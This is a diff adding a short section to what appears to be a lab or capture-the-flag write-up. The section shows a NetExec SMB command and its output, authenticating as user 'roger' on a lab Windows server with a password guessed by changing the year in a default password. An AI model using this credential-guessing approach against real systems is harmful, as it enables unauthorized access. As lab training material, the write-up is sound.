@@ -140,3 +140,13 @@ Mention of an exe
 
 Found a default password
 
+# Compromising `roger`
+
+```python
+❯❯❯ nxc smb winserver01.hs -u 'roger' -p 'NewUser2025!'
+SMB         10.1.28.11      445    WINSERVER01      [*] Windows Server 2022 Build 20348 x64 (name:WINSERVER01) (domain:Winserver01) (signing:False) (SMBv1:False)
+SMB         10.1.28.11      445    WINSERVER01      [+] Winserver01\roger:NewUser2025! 
+```
+
+So the password used in the pdf wasnt correct but simply changing the year allows me to auth as `roger`
+
